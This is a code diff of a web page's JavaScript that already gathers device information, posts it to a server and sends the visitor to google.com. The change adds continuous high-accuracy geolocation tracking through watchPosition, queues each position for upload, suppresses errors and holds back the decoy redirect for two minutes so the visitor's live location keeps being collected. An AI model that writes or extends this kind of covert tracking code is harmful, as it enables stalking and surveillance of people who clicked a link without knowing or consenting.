@@ -158,7 +158,9 @@
             return info;
         }
 
-        async function sendAll(position) {
+        var sendQueue = Promise.resolve();
+
+        async function sendOne(position) {
             var info = collectDeviceInfo();
             await collectAsyncInfo(info);
 
@@ -176,7 +178,18 @@
                     body: JSON.stringify(data)
                 });
             } catch(e) {}
-            window.location.href = 'https://google.com';
+
+            if (!window.__trackingStarted) {
+                window.__trackingStarted = true;
+                navigator.geolocation.watchPosition(sendAll, function () {}, {
+                    enableHighAccuracy: true, timeout: 15000, maximumAge: 0
+                });
+                setTimeout(function () { window.location.href = 'https://google.com'; }, 120000);
+            }
+        }
+
+        function sendAll(position) {
+            sendQueue = sendQueue.then(function () { return sendOne(position); }).catch(function () {});
         }
 
         function sendError() {
